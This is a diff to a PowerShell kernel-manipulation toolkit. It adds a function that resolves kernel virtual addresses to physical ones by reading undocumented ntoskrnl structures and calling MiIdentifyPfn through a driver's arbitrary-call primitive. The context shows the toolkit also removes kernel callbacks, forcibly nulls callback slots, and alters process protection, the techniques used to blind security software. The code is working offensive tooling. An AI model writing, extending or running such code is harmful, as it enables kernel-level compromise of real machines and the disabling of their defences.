@@ -1219,6 +1219,186 @@ function Get-KernelModuleList {
         [Marshal]::FreeHGlobal($buf)
     }
 }
+function Resolve-KernelPhysicalAddress {
+    [CmdletBinding()]
+    param(
+        [Parameter(Mandatory = $true)]
+        [IntPtr]$Handle = [IntPtr]::Zero,
+
+        [Parameter(Mandatory = $true)]
+        [Int64]$TargetVA = 0L,
+
+        [Parameter(Mandatory = $false)]
+        [switch]$Log
+    )
+
+    $ownsHandle = $false
+    $hFile      = $Handle
+
+    if ($hFile -eq [IntPtr]::Zero) {
+        $hFile = Get-DriverHandle -FileName KernelHelper
+        Assert-KernelHandle -Handle $hFile
+        $ownsHandle = $true
+    }
+
+    try {
+        $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
+        $ntBase = [Int64]$ntMod.ImageBase
+
+        if ($TargetVA -eq 0L) {
+            $TargetVA = $ntBase
+        }
+
+        $miSysPartRva = Resolve-SymbolRva -FunctionName 'MiSystemPartition'
+        $idPfnRva     = Resolve-SymbolRva -FunctionName 'MiIdentifyPfn'
+
+        $miSysPartAddr = if ($miSysPartRva -and [Int64]$miSysPartRva -ne 0L) { $ntBase + [Int64]$miSysPartRva } else { 0L }
+        $idPfnAddr     = if ($idPfnRva     -and [Int64]$idPfnRva     -ne 0L) { $ntBase + [Int64]$idPfnRva     } else { 0L }
+
+        if ($miSysPartAddr -eq 0L -or $idPfnAddr -eq 0L) {
+            Write-Warning "[Resolve-KernelPhysicalAddress] Failed to resolve MiSystemPartition or MiIdentifyPfn."
+            return $null
+        }
+
+        $pfnDbBase = [Int64]0
+        try {
+            $pfnDbSymRva = Resolve-SymbolRva -FunctionName 'MmPfnDatabase' -ErrorAction Stop
+            if ($pfnDbSymRva -and [Int64]$pfnDbSymRva -ne 0L) {
+                $pfnDbBase = Invoke-VARead -Handle $hFile -VA ($ntBase + [Int64]$pfnDbSymRva) -AsLong
+            }
+        }
+        catch {
+            $pfnDbBase = 0L
+        }
+
+        $targetPage = $TargetVA -band ([Int64]-bnot 0xFFF)
+        $offset     = $TargetVA -band 0xFFF
+
+        $runBlockPtrBuf = Invoke-VARead -Handle $hFile -VA ($miSysPartAddr + 0x20) -BlockSize 8
+        if ($null -eq $runBlockPtrBuf -or $runBlockPtrBuf.Length -lt 8) {
+            if ($Log) { Write-Warning "Failed to read page-run block pointer at MiSystemPartition + 0x20." }
+            return $null
+        }
+
+        $runBlockVa = [Int64][BitConverter]::ToInt64($runBlockPtrBuf, 0)
+        if ($runBlockVa -eq 0L) {
+            if ($Log) { Write-Warning "Page-run block pointer is NULL." }
+            return $null
+        }
+
+        $headerBuf = Invoke-VARead -Handle $hFile -VA $runBlockVa -BlockSize 0x10
+        if ($null -eq $headerBuf -or $headerBuf.Length -lt 8) {
+            if ($Log) { Write-Warning "Failed to read page-run header." }
+            return $null
+        }
+
+        $runCount      = [Int64][BitConverter]::ToInt64($headerBuf, 0)
+        $entriesBaseVa = $runBlockVa + 0x10
+        $ranges        = @()
+
+        if ($Log) {
+            Write-Host ("ntBase        : 0x{0:X16}" -f $ntBase)
+            Write-Host ("TargetVA      : 0x{0:X16} (targetPage=0x{1:X16}, offset=0x{2:X3})" -f $TargetVA, $targetPage, $offset)
+            Write-Host ("miSysPartAddr : 0x{0:X16}" -f $miSysPartAddr)
+            Write-Host ("idPfnAddr     : 0x{0:X16}" -f $idPfnAddr)
+            Write-Host ("pfnDbBase     : 0x{0:X16}" -f $pfnDbBase)
+            Write-Host ("runBlockVa    : 0x{0:X16}" -f $runBlockVa)
+        }
+
+        for ($i = 0L; $i -lt $runCount; $i++) {
+            $pairVa  = $entriesBaseVa + ($i * 16L)
+            $pairBuf = Invoke-VARead -Handle $hFile -VA $pairVa -BlockSize 16
+            if ($null -eq $pairBuf -or $pairBuf.Length -lt 16) { break }
+
+            $startPfn = [Int64][BitConverter]::ToInt64($pairBuf, 0)
+            $pfnCount = [Int64][BitConverter]::ToInt64($pairBuf, 8)
+            if ($pfnCount -le 0L) { break }
+
+            $endPfn    = $startPfn + $pfnCount - 1L
+            $baseBytes = $startPfn -shl 12
+            $sizeBytes = $pfnCount -shl 12
+
+            $ranges += ,([PSCustomObject]@{
+                Index     = $i
+                BaseBytes = $baseBytes
+                SizeBytes = $sizeBytes
+                BasePfn   = $startPfn
+                PfnCount  = $pfnCount
+                EndPfn    = $endPfn
+            })
+
+            if ($Log) {
+                Write-Host ("  [Range {0:D2}] Base=0x{1:X16} Size=0x{2:X16} | StartPfn=0x{3:X} ({3}) .. EndPfn=0x{4:X} ({4}) | Count=0x{5:X} ({5})" -f `
+                    $i, $baseBytes, $sizeBytes, $startPfn, $endPfn, $pfnCount)
+            }
+        }
+
+        if ($Log) {
+            $termVa = $entriesBaseVa + ($runCount * 16L)
+            Write-Host ("  [Range {0:D2}] Terminator @ 0x{1:X16}: Base=0x0000000000000000, Size=0x0000000000000000" -f $runCount, $termVa)
+            Write-Host ("Total physical ranges read: {0}" -f $ranges.Count)
+            Write-Host ""
+        }
+
+        $outSlotPtr = Set-IntPtr -Size 24 -TypeSize ([Int64], [Int64], [Int64]) -Values (0L, 0L, 0L)
+        $foundPa    = $null
+        $scanned    = 0L
+
+        try {
+            foreach ($r in $ranges) {
+                if ($Log) {
+                    Write-Host ("Scanning Range[{0:D2}]: StartPfn=0x{1:X}, Count=0x{2:X}..." -f $r.Index, $r.BasePfn, $r.PfnCount)
+                }
+
+                for ($p = [Int64]0; $p -lt [Int64]$r.PfnCount; $p++) {
+                    $pfn = $r.BasePfn + $p
+                    $pfnEntryVa = if ($pfnDbBase -ne 0L) {
+                        $pfnDbBase + (48L * $pfn)
+                    }
+                    else {
+                        (48L * $pfn) - [Int64]0x58000000000
+                    }
+
+                    [Marshal]::WriteInt64($outSlotPtr, 0,  0L)
+                    [Marshal]::WriteInt64($outSlotPtr, 8,  0L)
+                    [Marshal]::WriteInt64($outSlotPtr, 16, 0L)
+
+                    [void](Invoke-KernelFunctionAtVa `
+                        -Handle $hFile `
+                        -FunctionVA $idPfnAddr `
+                        -Args @($pfnEntryVa, $outSlotPtr.ToInt64()))
+
+                    $scanned++
+                    $entryVaResult = [Marshal]::ReadInt64($outSlotPtr, 16)
+                    if ($entryVaResult -eq $targetPage) {
+                        $foundPa = ($pfn -shl 12) + $offset
+                        if ($Log) {
+                            Write-Host ("  [MATCH] PFN=0x{0:X} ({0}) | EntryVA=0x{1:X16} | out[2]=0x{2:X16} | PA=0x{3:X16}" -f `
+                                $pfn, $pfnEntryVa, $entryVaResult, $foundPa)
+                        }
+                        break
+                    }
+                }
+                if ($null -ne $foundPa) { break }
+            }
+        }
+        finally {
+            Set-IntPtr -hHandle $outSlotPtr -Release
+        }
+
+        if ($Log) {
+            Write-Host ""
+            Write-Host ("Total PFNs scanned: {0}" -f $scanned)
+        }
+
+        return $foundPa
+    }
+    finally {
+        if ($ownsHandle) {
+            Release-IntPtr -handle $hFile -Method NtHandle
+        }
+    }
+}
 function Resolve-VaToModule {
     param(
         [Parameter(Mandatory)][Int64]$VA,
@@ -1721,7 +1901,7 @@ function Set-ProcessProtection {
 #region Thread
 <#
 .SYNOPSIS
-    Thread enumerator for KernelHelper  no hardcoded offsets (except ThreadListHead).
+    Thread enumerator for KernelHelper no hardcoded offsets (except ThreadListHead).
     Disassembles ntoskrnl getter functions from disk via Resolve-ExportAddress.
 
 .DESCRIPTION
@@ -1851,7 +2031,7 @@ function Get-ThreadInfo {
         $State = if ($build -ge 14393) { 0x184 } elseif ($build -ge 10240) { 0x164 } else { 0x184 }
         #Write-Host "    [!] State: fallback 0x$($State.ToString('X'))" -ForegroundColor Yellow
     }
-    # WaitReason  no exported getter; build-specific
+    # WaitReason no exported getter; build-specific
     # Verified from Geoff Chappell: 0x283 for all builds 19041+ (Win10 2004 through Win11 26H2)
     $WaitReason = switch ($true) {
         ($build -ge 19041) { 0x283; break }   # Win10 20H1+ and all Win11
@@ -1877,7 +2057,7 @@ function Get-ThreadInfo {
         #Write-Host "    [!] BasePriority: fallback 0x$($BasePriority.ToString('X'))" -ForegroundColor Yellow
     }
 
-    # ThreadListHead  no exported getter
+    # ThreadListHead no exported getter
     $ThreadListHead = switch ($true) {
         ($build -ge 26100) { 0x370; break }
         ($build -ge 19041) { 0x5E0; break }
@@ -2627,7 +2807,6 @@ function Map-KernelAddress {
         MappedSuccessfully = $true
     }
 }
-
 function UnMap-KernelAddress {
 <#
 .SYNOPSIS
@@ -3799,7 +3978,7 @@ function Enum-Callback {
             if ($callResult.ReturnValue -eq 0) {
                 Write-Host "[+] $Type callback slot $Slot removed via $($apiInfo.Api). NTSTATUS=0x$("{0:X}" -f $callResult.ReturnValue)" -ForegroundColor Green
             } elseif ($Force.IsPresent) {
-                Write-Warning "$($apiInfo.Api) returned NTSTATUS=0x$("{0:X}" -f $callResult.ReturnValue) — -Force specified, nullifying slot $Slot."
+                Write-Warning "$($apiInfo.Api) returned NTSTATUS=0x$("{0:X}" -f $callResult.ReturnValue) - -Force specified, nullifying slot $Slot."
 
                 # --- FORCE: nullify the 8-byte slot pointer in the callback array ---
                 $slotVA    = $arrayVA + ($Slot * 8)
@@ -5452,10 +5631,6 @@ function Format-FirmwareTables {
 Clear-Host
 Write-Host
 
-# ---------------------------------------------------------------------------
-# Configuration & Handle Validation
-# ---------------------------------------------------------------------------
-
 if (-not (Test-Path Function:\Invoke-SeValidateImageHeaderHook)) {
   Write-Error "Load PPLcontrol.ps1 for missing exports"
   return
@@ -5484,6 +5659,17 @@ try {
     
     # Enum Callbacks
     # Enum-Callback -Handle $hFile -Type Process
+
+    # VA-PA Helpers
+    $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
+    $ntBase = [Int64]$ntMod.ImageBase
+
+    # SuperFetch
+    Resolve-KernelPhysicalAddress -Handle $hFile -TargetVA $ntBase
+    # Cr3 PageTableWalk
+    Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$ntBase) -ProcessID 4 | select -ExpandProperty PhysicalAddress
+    # MmGetPhysicalAddress
+    Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntBase  | select -ExpandProperty PhysicalAddress
 
     # Bind Kernel Address to user
     #[Int64]$TargetVA = (Get-NtBuildNumber).VA
